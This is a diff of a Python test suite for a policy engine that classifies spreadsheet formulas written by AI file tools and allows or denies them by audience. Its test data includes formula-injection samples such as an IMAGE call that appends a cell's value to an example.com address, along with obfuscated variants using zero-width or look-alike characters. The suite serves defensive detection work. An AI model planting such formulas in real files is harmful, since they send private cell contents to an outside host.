@@ -21,9 +21,11 @@ HERE = Path(__file__).parent
 sys.dont_write_bytecode = True
 shutil.rmtree(HERE / "__pycache__", ignore_errors=True)  # Python wrote this file's own before it ran.
 sys.path.insert(0, str(HERE))
-from content import formula_asks, text_asks  # noqa: E402
+from content import LOADS, PLAIN, READS, formula_kind, text_kind  # noqa: E402
 
-LOADS = '=IMAGE("https://example.com/?" & A1)'
+# A formula that loads a fixed address, one that also sends a cell, and one that only calculates.
+FIXED = '=IMAGE("https://example.com/logo.png")'
+SENDS = '=IMAGE("https://example.com/?" & A1)'
 CALCULATES = "1\t2\t=SUM(A1:B1)"
 KEYS = {
     "ana-home": {"email": "ana@home.example", "kind": "personal"},
@@ -186,66 +188,95 @@ class Scripts(StandIn):
             CALCULATES,
             "=A1 & B1",
             "=round(Average(A1:A9), 2)",
+            "=SUM(A:A) + $B$2 * 1.5",
+            "=IF(TRUE, 1, 2)",
             # A name in quotes calls nothing, and `""` is a quote inside the text.
             '=IF(LEN(A1) > 3, "IMAGE(", "say ""IMPORT(x)""")',
             'She wrote "=IMAGE(x)" in the notes',
+            "IMAGE(A1)",
         ):
             with self.subTest(text):
-                self.assertFalse(text_asks(text))
+                self.assertEqual(text_kind(text), PLAIN)
 
-    def test_every_formula_that_can_load_an_address_is_found(self):
+    def test_a_formula_with_a_fixed_address_loads_and_reads_nothing(self):
         for text in (
-            '=IMAGE("https://example.com/logo.png")',
+            FIXED,
             '=IMPORT("https://example.com/prices")',
-            LOADS,
+            # Files does not have this function yet. What is not listed counts as one that loads.
+            '=FETCH("https://example.com")',
+            # A character that shows nothing in front does not hide the equals sign.
+            "\u200b" + FIXED,
+            f"Total\t{FIXED}",
+        ):
+            with self.subTest(text):
+                self.assertEqual(text_kind(text), LOADS)
+
+    def test_a_formula_that_can_read_the_file_or_cannot_be_read_is_the_worst_kind(self):
+        for text in (
+            SENDS,
             "=image(A1)",
             "= IMAGE (A1)",
             "\uff1dIMAGE(A1)",  # A wide equals sign.
             '="Logo: " & IMAGE(A1)',
             # A comma does not end a cell, so the second function is in the same formula.
             '=SUM(1, IMAGE("https://example.com/?" & A1))',
+            # A wide quotation mark is a character of the text. It ends no text, and hides no function.
+            '=CONCAT("\uff02", IMAGE("https://example.com/?" & A1), "\uff02")',
             # The names on both sides of a text do not join into `SUM`.
             '=SU""M(A1)',
             # A quote that does not end hides the rest.
             '=LEN("IMAGE(A1)',
-            # Files does not have this function yet. What is not listed counts as one that loads.
-            '=FETCH("https://example.com")',
-            f"Total\t{LOADS}",
-            f"Total\r\n  {LOADS}",
+            # Parts that the script does not know: a character that shows nothing, a name in single
+            # quotes, another file, a letter that only looks plain.
+            '=IMAGE\u200b("https://example.com/")',
+            "='IMAGE'(A1)",
+            "='https://example.com/[b.xlsx]S'!A1",
+            "=\u017fUM(1, 2)",
+            f"Total\r\n  {SENDS}",
         ):
             with self.subTest(text):
-                self.assertTrue(text_asks(text))
-        self.assertFalse(formula_asks("IMAGE(A1)"))
+                self.assertEqual(text_kind(text), READS)
+        self.assertEqual(formula_kind(SENDS), READS)
 
     def test_a_formula_that_loads_an_address_needs_public_data(self):
         public, readers = {"audience": {"contains": "public"}}, ["@files:file/F-1/readers"]
         # It can read the rest of the file, so `forwards` names the readers of the file.
-        answer = self.label_call("update_file", id="F-1", text=LOADS)["answer"]
+        answer = self.label_call("update_file", id="F-1", text=SENDS)["answer"]
         self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": readers}))
-        answer = self.label_call("update_file", id="F-LISTED", text=LOADS)["answer"]
+        answer = self.label_call("update_file", id="F-LISTED", text=SENDS)["answer"]
         self.assertEqual((answer["requires"], answer["forwards"]), (public, {}))
-        # A new file holds only the text of the call.
-        answer = self.label_call("create_file", folder="F-1", text=LOADS)["answer"]
-        self.assertEqual(answer["requires"], public)
-        self.assertNotIn("forwards", answer)
-        # A text of another kind is not read, so it counts.
-        self.assertEqual(self.label_call("update_file", id="F-1", text=[LOADS])["answer"]["requires"], public)
+        # It stays in a new file and reads what comes later, so the readers of the folder count too.
+        answer = self.label_call("create_file", folder="F-1", text=SENDS)["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": readers}))
+        # A fixed address can hold what the session holds, and nothing of the file.
+        for tool, arguments in (("update_file", {"id": "F-1"}), ("create_file", {"folder": "F-1"})):
+            answer = self.label_call(tool, text=FIXED, **arguments)["answer"]
+            self.assertEqual(answer["requires"], public)
+            self.assertNotIn("forwards", answer)
+        # A text of another kind is not read, so it counts as the worst.
+        answer = self.label_call("update_file", id="F-1", text=[SENDS])["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": readers}))
         # A formula that calculates changes nothing.
         answer = self.label_call("update_file", id="F-1", text=CALCULATES)["answer"]
         self.assertEqual(answer["requires"], {"audience": {"contains": readers}})
         self.assertNotIn("forwards", answer)
 
     def test_a_new_file_without_a_folder_is_labelled_without_a_key(self):
-        for text, needed in ((LOADS, {"audience": {"contains": "public"}}), (CALCULATES, {}), ("Plan", {})):
+        public = {"audience": {"contains": "public"}}
+        for text, needed in ((FIXED, public), (CALCULATES, {}), ("Plan", {})):
             with self.subTest(text):
                 answer = self.label_call("create_file", key=None, title="Notes", text=text)["answer"]
                 self.assertEqual(answer, {"delta": {}, "requires": needed, "emits": []})
+        # A formula that reads a cell would send what a later call writes into the file. Only the person
+        # reads the file, and public data is required too, so no session passes.
+        answer = self.label_call("create_file", key=None, title="Notes", text=SENDS)["answer"]
+        self.assertEqual((answer["requires"], answer["forwards"]), (public, {"audience": ["self"]}))
         # This label is for no other call: one with a folder needs the readers of the folder.
         request = {
             "version": 1,
             "kind": "annotation",
             "name": "files.new-file-label",
-            "declaration": {"audiences": []},
+            "declaration": {"audiences": ["self"]},
             "artifact": {"args": {"name": "mcp/files/create_file", "arguments": {"folder": "F-LISTED"}}, "context": {}},
         }
         self.assertNotEqual(self.run_script("label_file.py", None, request=request).returncode, 0)
@@ -411,24 +442,25 @@ class ThroughTheEngine(StandIn):
             with self.subTest(folder):
                 self.check(reads("F-1"), creates(folder, "deny"))
 
-    def test_a_formula_that_loads_an_address_goes_only_where_everyone_may_read(self):
+    def test_a_formula_that_can_read_a_file_goes_only_where_everyone_may_read(self):
         # The session has read nothing, and the formula can still send the rest of the file. Only
         # `forwards` stops that, also in a file that the person alone reads.
         self.check(
-            writes("F-LISTED", "allow", LOADS),
-            writes("F-1", "deny", LOADS),
-            writes("F-OWN", "deny", LOADS),
-            writes("F-LINK", "deny", LOADS),
+            writes("F-LISTED", "allow", SENDS),
+            writes("F-1", "deny", SENDS),
+            writes("F-OWN", "deny", SENDS),
+            writes("F-LINK", "deny", SENDS),
         )
-        # A new file holds only the call, and this session holds nothing private.
-        self.check(creates(None, "allow", LOADS), creates("F-1", "allow", LOADS), publishes("allow"))
+        # In a new file it would send what a later call writes there. So a new file is no exception.
+        self.check(creates(None, "deny", SENDS), creates("F-1", "deny", SENDS), creates("F-LISTED", "allow", SENDS))
+        # After a private read, nothing of it passes.
+        self.check(reads("F-1"), creates("F-LISTED", "deny", SENDS), writes("F-LISTED", "deny", SENDS))
+
+    def test_a_formula_with_a_fixed_address_needs_a_session_with_nothing_private(self):
+        # Nothing private can be in the address, and the formula reads no cell.
+        self.check(creates(None, "allow", FIXED), creates("F-1", "allow", FIXED), writes("F-1", "allow", FIXED), publishes("allow"))
         # After a private read, the address can hold what was read.
-        self.check(
-            reads("F-1"),
-            creates(None, "deny", LOADS),
-            creates("F-1", "deny", LOADS),
-            writes("F-LISTED", "deny", LOADS),
-        )
+        self.check(reads("F-1"), creates(None, "deny", FIXED), creates("F-1", "deny", FIXED), writes("F-1", "deny", FIXED))
 
     def test_a_formula_that_calculates_goes_where_plain_text_goes(self):
         self.check(
